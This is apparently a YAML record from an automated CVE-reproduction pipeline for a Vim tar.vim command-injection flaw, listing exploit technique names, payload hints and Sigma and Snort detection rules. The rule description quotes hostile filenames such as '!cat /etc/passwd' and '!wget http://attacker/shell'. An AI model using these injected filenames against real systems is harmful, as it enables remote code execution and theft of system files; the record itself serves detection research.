@@ -1,0 +1,71 @@
+package: vim
+ecosystem: pypi
+cve_count: 1
+build:
+  working_base_image: python:3.11-slim
+  working_deps: []
+  env_requirements: []
+  dockerfile_notes:
+  - PyPI vim package is not real, install system vim instead
+  - Use --no-cache-dir with pip install to avoid caching issues
+  - Handle non-existent PyPI packages with || true
+  failed_approaches: []
+exploit:
+  known_endpoints: []
+  auth_mechanism: ''
+  effective_techniques:
+  - command_injection_via_vim_read_unsanitized_fname
+  - rce_confirmation_via_id_whoami_commands
+  - sensitive_file_exfiltration_via_cat_command_injection
+  - etc_passwd_read_via_shell_injection
+  - arbitrary_file_write_via_echo_redirect
+  - full_tar_vim_simulation_via_create_and_process_endpoint
+  failed_techniques: []
+  payload_hints:
+  - Werkzeug/3.1.8 Python server indicates potential Flask app vulnerability
+  - Multiple GET requests succeeded, check for unauthenticated endpoints
+  - File operations via vim are vulnerable to injection attacks
+  - RCE was confirmed via id and whoami commands, check for other executables
+  - Server responds to various commands, analyze response patterns for more info
+detection:
+  effective_rule_patterns:
+  - "title: CVE-2025-27423 Vim tar.vim Command Injection via Bang-Prefixed Filename\n\
+    id: 94b06ea7-c352-5049-98bf-52d6fbde125a\nstatus: experimental\nlevel: high\n\
+    description: >\n  Detects exploitation of CVE-2025-27423, a CWE-77 command injection\
+    \ vulnerability\n  in Vim's tar.vim plugin. When a tar archive entry filename\
+    \ begins with '!' (bang),\n  it is passed unsanitized to 'exe \"read \".fname',\
+    \ causing arbitrary shell command\n  execution. Attackers supply filenames such\
+    \ as '!id', '!cat /etc/passwd', or\n  '!wget http://attacker/shell' to achieve\
+    \ RCE. Detects both the injected fname\n  parameter in request bodies and command-output\
+    \ leakage in JSON responses.\nlogsource:\n  category: webserver\ndetection:\n\
+    \  selection_fname_bang:\n    cs-body|re: '\"fname\"\\s*:\\s*\"![^\"]{1,200}\"\
+    '\n  selection_fname_query:\n    cs-uri-query|re: '(?i)fname=![^&\\s]{1,200}'\n\
+    \  selection_vim_exec_pattern:\n    cs-body|re: '(?i)\"fname\"\\s*:\\s*\"![^\"\
+    ]*(/etc/|/proc/|/var/|/root/|/home/|/app/|/tmp/|/usr/|/bin/|/sbin/)'\n  selection_response_rce:\n\
+    \    cs-body|re: '(?i)\"output_file_content\"\\s*:\\s*\"[^\"]*uid=\\d+|[^\"]*root:[^\"\
+    ]*:/bin/'\n  condition: selection_fname_bang or selection_fname_query or selection_vim_exec_pattern\
+    \ or selection_response_rce\nfalsepositives:\n  - Legitimate applications that\
+    \ accept filenames starting with '!' for non-Vim purposes\n  - Automated security\
+    \ scanners probing for this vulnerability\ntags:\n  - attack.execution\n  - attack.t1059\n\
+    \  - attack.t1059.004\n  - cwe.77\n  - cve.2025-27423"
+  - alert tcp $EXTERNAL_NET any -> $HOME_NET $HTTP_PORTS (msg:"ET EXPLOIT CVE-2025-27423
+    Vim tar.vim Bang-Prefix Command Injection"; flow:to_server,established; content:"fname";
+    http_client_body; content:"!"; within:20; http_client_body; pcre:"/\"fname\"\s*:\s*\"![^\"]{0,200}\"/Pi";
+    classtype:web-application-attack; sid:9089703; rev:1; reference:cve,2025-27423;
+    reference:cwe,77;)
+  indicator_types:
+  - sigma
+  - snort
+cve_history:
+- cve_id: CVE-2025-27423
+  level: 3
+  techniques:
+  - command_injection_via_vim_read_unsanitized_fname
+  - rce_confirmation_via_id_whoami_commands
+  - sensitive_file_exfiltration_via_cat_command_injection
+  - etc_passwd_read_via_shell_injection
+  - arbitrary_file_write_via_echo_redirect
+  - full_tar_vim_simulation_via_create_and_process_endpoint
+  build_attempts: 3
+  build_success: true
+  timestamp: '2026-04-27T00:46:07.652304'
